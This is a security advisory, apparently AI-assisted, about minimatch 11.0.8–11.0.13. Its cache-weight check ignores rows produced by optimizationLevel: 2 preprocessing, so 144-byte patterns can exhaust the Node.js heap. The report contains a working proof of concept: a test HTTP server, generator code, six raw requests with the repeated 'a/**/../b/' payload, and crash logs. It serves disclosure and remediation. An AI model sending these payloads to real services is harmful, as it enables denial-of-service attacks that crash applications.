@@ -1,0 +1,414 @@
+minimatch cache weight ignores optimizationLevel:2 row expansion, retaining about 50 MB per 144-byte pattern and exhausting the Node.js heap
+
+## Summary
+
+The top-level `minimatch()` function stores every compiled `Minimatch` object in a module-global cache. Release 11.0.8 added `cacheWeight()` to stop the cache retaining large brace expansions (GHSA-hqmv-qgp3-jx75 / CVE-2026-140007). `cacheWeight()` sums the pattern length and the lengths of the rows in `mm.globSet`; it ignores the rows produced later by the `optimizationLevel: 2` preprocessor. `firstPhasePreProcess()` expands each `**/..` pair by duplicating the pattern row, doubling the row count per occurrence. A 144-byte pattern with 14 such pairs has one `globSet` row and a computed weight of 289, below the 4,096-entry limit, so the object is cached; after preprocessing it holds 2^14 = 16,384 rows in `globParts` and `set`.
+
+When the same candidate path is matched repeatedly, the module-level `lastChecked` shortcut skips the pre-check for later cached objects and each of their 16,384 rows fills the per-object `#globstarParts` cache. The retained heap measured about 50 MB per cached entry. In a loopback HTTP service started with `--max-old-space-size=256`, five requests carrying distinct 144-byte patterns (169-byte JSON bodies, 288-byte requests) returned HTTP 200 `false`, and the sixth request terminated the process: V8 printed `FATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory`, the server exited with code 134, and the client received no response (0 bytes, ECONNRESET after 1,818 ms). With `--max-old-space-size=128`, the third distinct pattern already exhausted the heap (heapUsed 48.9 MB, 92.6 MB, 144.5 MB after calls 0, 1 and 2). A process with a larger heap simply dies later; the weight check never bounds these entries.
+
+## Affected versions and environment
+
+- Affected: npm package `minimatch` 11.0.8 through the latest release 11.0.13. This is the residual after the GHSA-hqmv-qgp3-jx75 cache-weight fix: versions 11.0.3-11.0.7 lack the weight check and are covered by that advisory. `v11.0.8` added `cacheWeight()` (`d70a7bb`, "Add item weight to cache"), which still reads only `mm.globSet`.
+- Latest release: tag `v11.0.13` (annotated tag object `d8947e207d41d1a138b41953a8ceae6e6c8658ee`, peeled commit `7bfca998227b6ccbc696d89b551777978741b72b`). The default branch HEAD is `38df19ab95a77f01c80c3200187bda132db29982` (2026-12-13); `git diff v11.0.13..HEAD -- src package.json` is empty. Blobs at that commit: `src/index.ts` `4c24a9faa840026f0b6515e1ae055bf6ae7cc735`, `package.json` `3bf890940bab6f9a2d83bf632593726f6190ebe8`, dependency `dist/esm/index.js` `2def91caa8aacbd499c12499c44d4d1dd73bc656`.
+- A fresh `npm install minimatch@11.0.13` reproduced the growth with Node.js `--max-old-space-size=128`: heapUsed 48.9 MB, 92.6 MB and 144.5 MB after the first three distinct patterns, then `FATAL ERROR: Reached heap limit` and exit code 134.
+- Policy: the repository contains no `SECURITY.md` in its tree or history, and GitHub reports no security policy; there is no scope or AI policy page to follow. The maintainers published GHSA-hqmv-qgp3-jx75 (medium, `CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H`) for the same global cache memory-exhaustion problem and fixed it by adding the weight check, so cache memory exhaustion is in scope. No policy page excludes resource exhaustion. A search of issues, pull requests, commits and advisories found no report of the `optimizationLevel: 2` expansion undercount.
+- Reproduced on Node.js v25.8.0, Windows 11 x64, against a loopback HTTP service on 127.0.0.1. Pure JavaScript runtime: no ASan/UBSan instrumentation applies.
+
+## Root cause
+
+`src/index.ts`, lines 150-172:
+
+```ts
+// So it keeps 256 to 512 objects.
+// The patterns can come from users, so the cache is also bounded by
+// the total weight of the objects (see cacheWeight()), and an object
+// that is too heavy is never kept. Otherwise a few unique patterns
+// with large brace expansions would fill the heap.
+let cache = new Map<number | string, Map<string, Minimatch>>()
+let oldCache = new Map<number | string, Map<string, Minimatch>>()
+let cacheSize = 0
+let cacheTotalWeight = 0
+const cacheMax = 256
+const cacheMaxWeight = 1 << 15
+const cacheMaxEntryWeight = 1 << 12
+
+// About the memory that a compiled object keeps: the pattern and the
+// expanded patterns, of which each row in set is made.
+const cacheWeight = (mm: Minimatch): number => {
+  let w = mm.pattern.length
+  for (const s of mm.globSet) {
+    w += s.length + 1
+    if (w > cacheMaxEntryWeight) break
+  }
+  return w
+}
+```
+
+`src/index.ts`, lines 339-364, uses that weight to decide whether to retain the object:
+
+```ts
+const cachedMinimatch = (pattern: string, options?: MinimatchOptions) => {
+  options ||= noOptions
+  const key = optionsKey(options)
+  let mm = cache.get(key)?.get(pattern)
+  if (mm) return mm
+  mm =
+    oldCache.get(key)?.get(pattern) ??
+    new Minimatch(pattern, copyOptions(options))
+  const weight = cacheWeight(mm)
+  // too big to keep, so it is compiled again each time
+  if (weight > cacheMaxEntryWeight) return mm
+  if (
+    cacheSize >= cacheMax ||
+    cacheTotalWeight + weight > cacheMaxWeight
+  ) {
+    oldCache = cache
+    cache = new Map()
+    cacheSize = 0
+    cacheTotalWeight = 0
+  }
+  let byPattern = cache.get(key)
+  if (!byPattern) cache.set(key, (byPattern = new Map()))
+  byPattern.set(pattern, mm)
+  cacheSize++
+  cacheTotalWeight += weight
+  return mm
+}
+```
+
+`src/index.ts`, lines 1019-1035, shows what `globSet` contains: the brace-expanded rows before the level-2 preprocessing:
+
+```ts
+    // step 1: figure out negation, etc.
+    this.parseNegate()
+
+    // step 2: expand braces
+    this.globSet = [...new Set(this.#expandBraces())]
+
+    // step 3: now we have a set, so turn each one into a series of
+    // path-portion matching patterns.
+    // These will be Matchers, except in the case of "**", which is
+    // set to the GLOBSTAR object for globstar behavior,
+    // and will not contain any / characters
+    //
+    // First, we preprocess to make the glob pattern sets a bit simpler
+    // and deduped.  There are some perf-killing patterns that can cause
+    // problems with a glob walk, but we can simplify them down a bit.
+    const rawGlobParts = this.globSet.map(s => this.#slashSplit(s))
+    this.globParts = this.preprocess(rawGlobParts)
+```
+
+`preprocess()` calls the level-2 pass when the option is set (`src/index.ts:1221-1226`):
+
+```ts
+    const { optimizationLevel = 1 } = this.options
+
+    if (optimizationLevel >= 2) {
+      // aggressive optimization for the purpose of fs walking
+      globParts = this.firstPhasePreProcess(globParts)
+      globParts = this.secondPhasePreProcess(globParts)
+    } else if (optimizationLevel >= 1) {
+```
+
+`firstPhasePreProcess()` duplicates the row for every `**/..` pair; the limits allow far more rows than the weight check anticipates (`src/index.ts:1597-1614`):
+
+```ts
+          // Check before changing parts or allocating the new row.
+          const addedCells = parts.length - 1
+          if (
+            globParts.length >= braceExpandMax ||
+            splitCells + addedCells > maxSplitCells
+          ) {
+            throw new RangeError(
+              `optimizationLevel 2: too many patterns from '**/..'`,
+            )
+          }
+          didSomething = true
+          // edit parts in place, and push the new one
+          parts.splice(gs, 1)
+          const other = parts.slice(0)
+          other[gs] = '**'
+          splitCells += addedCells
+          globParts.push(other)
+          gs--
+```
+
+The default `braceExpandMax` is 100,000 and `maxSplitCells` is 1,000,000 (`src/index.ts:1561-1565`), so 14 pairs produce 16,384 rows without throwing; 15 pairs (32,768 rows) would also fit, and the exception only triggers later. `globParts` is then compiled into `this.set` (16,384 row arrays of parsed matchers).
+
+The per-entry retention grows further because of `lastChecked` (`src/index.ts:684-687` and `2284-2294`):
+
+```ts
+// The last path that Minimatch#match checked before splitting it. If
+// the same path is checked again, it is being tested against many
+// patterns, so it is split and the parts are kept for the others.
+let lastChecked: string | undefined
+```
+
+```ts
+      if (
+        !partial &&
+        !this.#form &&
+        (this.#endCheck || this.#literalCheck) &&
+        lastChecked !== f
+      ) {
+        lastChecked = f
+        const can = this.#canMatch(f)
+        if (can === 'no') return options.flipNegate ? false : this.negate
+        if (can === 'yes') return options.flipNegate ? true : !this.negate
+      }
+```
+
+For the first cached pattern, `lastChecked` becomes the path string; every later distinct pattern with the same path skips `#canMatch` and walks all 16,384 rows. `#getGlobstarParts()` (`src/index.ts:1924-1967`) then fills `this.#globstarParts` (a `WeakMap` declared at line 874) with parsed segments for each row, keeping roughly 50 MB per cached object.
+
+Sequence of events:
+
+1. The HTTP request body is JSON `{"path":"q","pattern":"a/**/../b/a/**/../b/.../x/y0"}`, where `'a/**/../b/'` is repeated 14 times and a digit is appended. The pattern is 144 bytes; the JSON body is 169 bytes and the full request is 288 bytes.
+2. The handler calls `minimatch('q', pattern, { optimizationLevel: 2 })`. The module cache misses, so `new Minimatch(pattern, options)` compiles the pattern.
+3. `globSet` holds one row. `preprocess()` calls `firstPhasePreProcess()`, which duplicates rows for each of the 14 `**/..` pairs and returns 16,384 rows. `this.set` is built from them.
+4. `cacheWeight()` measures the pattern (144) plus the single `globSet` row (145), returning 289. Since 289 is far below `cacheMaxEntryWeight` (4,096), `cachedMinimatch()` stores the 16,384-row object in the global cache and adds only 289 to `cacheTotalWeight`.
+5. The handler calls `match('q')`. The first call sets `lastChecked = 'q'`; subsequent distinct cached patterns see `lastChecked === 'q'`, skip `#canMatch`, and evaluate all 16,384 rows, populating `#globstarParts` and retaining their parsed structure.
+6. With a fresh unique pattern per request, the heap grows about 50 MB per cached entry. Under a 256 MB heap cap the sixth request fails during compilation with a V8 fatal OOM; the server exits with code 134 without writing a response.
+
+## Proof of concept
+
+A minimal cache-exercise HTTP service was bound to 127.0.0.1. The request body is JSON with `path` and `pattern`; the handler calls `minimatch(path, pattern, { optimizationLevel: 2 })` and returns the boolean:
+
+```js
+const server = http.createServer((req, res) => {
+  const chunks = [];
+  req.on('data', (c) => chunks.push(c));
+  req.on('end', () => {
+    const body = Buffer.concat(chunks).toString('utf8');
+    const obj = JSON.parse(body);
+    const out = minimatch(obj.path, obj.pattern, { optimizationLevel: 2 });
+    const buf = Buffer.from(String(out), 'utf8');
+    res.writeHead(200, {
+      'Content-Type': 'text/plain; charset=utf-8',
+      'Content-Length': String(buf.length),
+      'Connection': 'close'
+    });
+    res.end(buf);
+  });
+});
+```
+
+The six request bodies are generated as:
+
+```js
+const base = 'a/**/../b/'.repeat(14) + 'x/y'   // 143 bytes
+const body = JSON.stringify({ path: 'q', pattern: base + String(i) }) // i = 0..5, 169 bytes each
+```
+
+The service was started with Node.js `--max-old-space-size=256`. A raw TCP driver sends the six requests one at a time to the same process, each on a new HTTP/1.1 connection with `Connection: close`, and records every request/response pair and the child exit status. Line endings in the displayed copies are LF; the captured bytes use CRLF.
+
+### Step 1: unique 144-byte pattern 0
+
+Raw request (288 bytes total, sha256 `b76174dce6f996f94f2e1347fb1f80f381029a548d43cfe9333da00de469c335`):
+
+```http
+POST /cache HTTP/1.1
+Host: 127.0.0.1:29084
+Content-Type: application/json
+Content-Length: 169
+Connection: close
+
+{"path":"q","pattern":"a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/x/y0"}
+```
+
+Raw response (140 bytes, sha256 `6787122ac18f1ade6ad55c55ebc64b81e40bed4dce92000c54abbe9e1cc18a71`):
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 5
+Connection: close
+Date: Wed, 16 Dec 2026 05:16:23 GMT
+
+false
+```
+
+Returned HTTP 200, body `false`, in 257 ms; the server stayed up.
+
+
+### Step 2: unique 144-byte pattern 1
+
+Raw request (288 bytes total, sha256 `46b5bf73b7e7d114661e606f249d77f9cf980d816bdfae7f1d596baea6fc1b62`):
+
+```http
+POST /cache HTTP/1.1
+Host: 127.0.0.1:29084
+Content-Type: application/json
+Content-Length: 169
+Connection: close
+
+{"path":"q","pattern":"a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/x/y1"}
+```
+
+Raw response (140 bytes, sha256 `6787122ac18f1ade6ad55c55ebc64b81e40bed4dce92000c54abbe9e1cc18a71`):
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 5
+Connection: close
+Date: Wed, 16 Dec 2026 05:16:23 GMT
+
+false
+```
+
+Returned HTTP 200, body `false`, in 316 ms; the server stayed up.
+
+
+### Step 3: unique 144-byte pattern 2
+
+Raw request (288 bytes total, sha256 `a5beb2bd5373f4cd7358ff5484e3651f172a82bac578cc93df5f5a2dc33d037e`):
+
+```http
+POST /cache HTTP/1.1
+Host: 127.0.0.1:29084
+Content-Type: application/json
+Content-Length: 169
+Connection: close
+
+{"path":"q","pattern":"a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/x/y2"}
+```
+
+Raw response (140 bytes, sha256 `09fa7b052d0c89c48888c91ad35a3d84456fb0257ca04c872d383475b73ebfe2`):
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 5
+Connection: close
+Date: Wed, 16 Dec 2026 05:16:24 GMT
+
+false
+```
+
+Returned HTTP 200, body `false`, in 306 ms; the server stayed up.
+
+
+### Step 4: unique 144-byte pattern 3
+
+Raw request (288 bytes total, sha256 `36407196006c318b0f5823f6f4b557c9d47e6f25fe42413d5fa720a59be8fa6f`):
+
+```http
+POST /cache HTTP/1.1
+Host: 127.0.0.1:29084
+Content-Type: application/json
+Content-Length: 169
+Connection: close
+
+{"path":"q","pattern":"a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/x/y3"}
+```
+
+Raw response (140 bytes, sha256 `09fa7b052d0c89c48888c91ad35a3d84456fb0257ca04c872d383475b73ebfe2`):
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 5
+Connection: close
+Date: Wed, 16 Dec 2026 05:16:24 GMT
+
+false
+```
+
+Returned HTTP 200, body `false`, in 252 ms; the server stayed up.
+
+
+### Step 5: unique 144-byte pattern 4
+
+Raw request (288 bytes total, sha256 `4df3702e510c56c641b1cbb3ceee852e272c946a7d6e9fc2245ac68ba8f3680b`):
+
+```http
+POST /cache HTTP/1.1
+Host: 127.0.0.1:29084
+Content-Type: application/json
+Content-Length: 169
+Connection: close
+
+{"path":"q","pattern":"a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/x/y4"}
+```
+
+Raw response (140 bytes, sha256 `09fa7b052d0c89c48888c91ad35a3d84456fb0257ca04c872d383475b73ebfe2`):
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/plain; charset=utf-8
+Content-Length: 5
+Connection: close
+Date: Wed, 16 Dec 2026 05:16:24 GMT
+
+false
+```
+
+Returned HTTP 200, body `false`, in 559 ms; the server stayed up.
+
+
+### Step 6: unique 144-byte pattern 5
+
+Raw request (288 bytes total, sha256 `5396183daaccc86971172e12ecace8e4626cfc3ca06f1ae4c95958082a08c5f9`):
+
+```http
+POST /cache HTTP/1.1
+Host: 127.0.0.1:29084
+Content-Type: application/json
+Content-Length: 169
+Connection: close
+
+{"path":"q","pattern":"a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/a/**/../b/x/y5"}
+```
+
+Raw response (0 bytes, sha256 `e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855`; no response bytes were written):
+
+```http
+
+```
+
+No response bytes were written: the client saw ECONNRESET after 1818 ms. The server process exited with code 134.
+
+
+Server stderr at the fatal error ("<--- Last few GCs --->" and the native stack trace omitted; the fatal line is shown verbatim):
+
+```text
+FATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory
+```
+
+
+Direct heap growth measured in a standalone process with `--max-old-space-size=128` shows the same retention per call (the process dies on the third unique pattern):
+
+```js
+import { minimatch } from 'minimatch'
+const base = 'a/**/../b/'.repeat(14) + 'x/y'
+for (let i = 0; i < 20; i++) {
+  const pat = base + i
+  minimatch('q', pat, { optimizationLevel: 2 })
+  const m = process.memoryUsage()
+  console.log('i=' + i, 'heapMB=' + (m.heapUsed / 1048576).toFixed(1))
+}
+```
+
+```text
+i=0 heapMB=48.9
+i=1 heapMB=92.6
+i=2 heapMB=144.5
+FATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory
+exit=134
+```
+
+The growth is about 45-50 MB per cached unique pattern with the same candidate path;
+
+## Impact
+
+CVSS 3.1: 5.9 (`CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H`). CWE-400 (Uncontrolled Resource Consumption), CWE-770 (Allocation of Resources Without Limits or Throttling).
+
+The cache is module-global and shared by every `minimatch()` caller in the process. It is reachable whenever an application passes untrusted pattern strings to `minimatch()` with `optimizationLevel: 2`; that option is non-default, which matches the attack complexity selected above and the scoring of GHSA-hqmv-qgp3-jx75. A 144-byte input expands to 16,384 rows and retains roughly 50 MB of heap. In a 256 MB Node.js heap the sixth unique pattern terminates the process; hosts with 128 MB die on the third. Larger heaps only delay exhaustion, and the process loses all in-flight work when V8 aborts on OOM. No memory corruption or privilege escalation is involved.
+
+## Suggested remediation
+
+Compute the cache weight from the expanded matcher state after preprocessing, not from `globSet` alone: for example sum `mm.pattern.length` plus the lengths and fixed per-row overhead of `mm.globParts` and `mm.set`, or store the number of rows and total portion count returned by `firstPhasePreProcess()`. Treat a level-2 expansion above a small row threshold as too heavy to cache (`weight > cacheMaxEntryWeight`) so the object is recompiled instead of retained. Also bound `firstPhasePreProcess()`'s row growth independently of `braceExpandMax` (the current 100,000-row limit allows 16,384 rows in a single cached entry), and add a regression test that calls `minimatch('q', 'a/**/../b/'.repeat(14) + 'x/y0', { optimizationLevel: 2 })` and asserts the cache rejects or accounts for the expanded rows.
+
+## AI assistance disclosure
+
+This report was prepared with AI assistance.
